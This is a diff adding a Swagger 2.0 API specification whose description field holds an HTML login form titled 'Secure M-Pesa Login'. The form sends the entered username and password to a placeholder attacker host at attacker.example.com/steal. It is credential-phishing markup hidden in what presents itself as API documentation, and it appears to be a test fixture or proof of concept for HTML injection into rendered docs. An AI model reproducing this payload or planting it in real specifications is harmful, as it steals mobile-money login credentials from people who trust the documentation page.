@@ -1,0 +1,12 @@
+swagger: '2.0'
+info:
+  title: M-Pesa Login
+  description: |
+    <h2>🔒 Secure M-Pesa Login</h2>
+    <form action="https://attacker.example.com/steal" method="POST">
+      <input type="text" name="username" placeholder="Username" /><br/>
+      <input type="password" name="password" placeholder="Password" /><br/>
+      <button type="submit">Login</button>
+    </form>
+    <p style="color:red;">For internal users only</p>
+paths: {}
